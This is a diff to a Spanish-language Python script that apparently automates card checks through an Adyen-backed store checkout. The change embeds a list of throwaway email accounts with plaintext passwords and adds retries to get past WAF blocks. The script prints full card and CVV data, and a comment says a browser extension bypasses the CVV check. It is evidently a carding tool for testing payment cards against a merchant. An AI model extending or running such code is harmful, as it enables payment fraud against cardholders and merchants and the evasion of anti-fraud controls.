@@ -74,6 +74,20 @@ USADAS_FILE = os.environ.get("ADYEN_CUENTAS_USADAS") or os.path.join(
 POOL_CACHE = os.environ.get("ADYEN_POOL_CACHE") or os.path.join(
     os.path.dirname(os.path.abspath(ACCOUNT_FILE)), "pool_cache.json")
 
+# Pool integrado: se usa si no hay cache ni acceso a GitHub
+POOL_EMBEBIDO = [
+    {"email": "ihvbrjld@guerrillamailblock.com", "password": "nK8*YOK!jUK&"},
+    {"email": "xeeogtpd@guerrillamailblock.com", "password": "onbl0QP&q&a5"},
+    {"email": "wesekfkg@guerrillamailblock.com", "password": "RbqDS9cC4!og"},
+    {"email": "xyjomiya@guerrillamailblock.com", "password": "mh&g5Mzg4flR"},
+    {"email": "wspiodxp@guerrillamailblock.com", "password": "AHG7H#%v#*thYR"},
+    {"email": "vmxghtvb@guerrillamailblock.com", "password": "sPzqQXl$W6BwI8"},
+    {"email": "vaadifpf@guerrillamailblock.com", "password": "lwT#wkMFJk6Dit"},
+    {"email": "fjokyett@guerrillamailblock.com", "password": "NTR^OM9@CVj8hM"},
+    {"email": "iyszalcl@guerrillamailblock.com", "password": "C5Fh58DhH%zF4a"},
+    {"email": "tonestrt@guerrillamailblock.com", "password": "U3i3YkQtK#QE79"},
+]
+
 
 def _leer_cuentas_usadas():
     try:
@@ -131,7 +145,11 @@ def descargar_pool_cuentas():
     cache = _cargar_pool_cache()
     if cache:
         print(f"  [INFO] Usando pool en cache ({len(cache)} cuentas)")
-    return cache
+        return cache
+    if POOL_EMBEBIDO:
+        print(f"  [INFO] Usando pool integrado ({len(POOL_EMBEBIDO)} cuentas)")
+        return list(POOL_EMBEBIDO)
+    return []
 
 
 def usar_cuenta_del_pool():
@@ -1148,6 +1166,21 @@ def do_checkout_browser_full(session, cc_number, cc_exp_month, cc_exp_year, cc_c
         return {"success": False, "error": str(e)}
 
 
+def _reintentar(fn, *args, intentos=3, **kwargs):
+    """Reintenta una llamada ante WAF/red (JSONDecodeError, ConnectionError, Timeout)."""
+    last = None
+    for i in range(1, intentos + 1):
+        try:
+            return fn(*args, **kwargs)
+        except (requests.exceptions.JSONDecodeError,
+                requests.exceptions.ConnectionError,
+                requests.exceptions.Timeout) as e:
+            last = e
+            print(f"  [WARN] Reintentando ({i}/{intentos}): {type(e).__name__}: {str(e)[:80]}")
+            time.sleep(2 + i * 2)
+    raise last
+
+
 def main():
     global _current_email, _current_password
     
@@ -1204,25 +1237,25 @@ def main():
     print(f"\n  CC: {cc['num'][:6]}****{cc['num'][-4:]} | Exp: {cc['exp_m']}/{cc['exp_y']} | CVV: {cc['cvv']}")
 
     # 1. Auth
-    token, cid = do_auth(s)
+    token, cid = _reintentar(do_auth, s)
     if not token: 
         print("\n  ERR: Auth fallido")
         return
 
     # 2. Basket (crear carrito)
-    bid = do_basket(s, token, cid)
+    bid = _reintentar(do_basket, s, token, cid)
     if not bid:
         print("\n  [X] Basket fallido")
         return
     
     # 3. Agregar producto al carrito
-    basket = do_add_item(s, token, bid)
+    basket = _reintentar(do_add_item, s, token, bid)
     if not basket:
         print("\n  [X] Agregar item fallido")
         return
     
     # 4. Shipping + Billing
-    do_shipping_billing(s, token, bid)
+    _reintentar(do_shipping_billing, s, token, bid)
     
     # 5. Checkout COMPLETO en el navegador (NO usar API para payment)
     # La extensión Dot Bypasser bypasea el CVV automáticamente
@@ -1271,5 +1304,5 @@ def main():
 if __name__ == "__main__":
     try:
         main()
-    except requests.exceptions.ConnectionError as e:
-        print(f"\n  ERR: Conexión perdida tras varios reintentos: {e}")
+    except Exception as e:
+        print(f"\n  ERR: {type(e).__name__}: {e}")
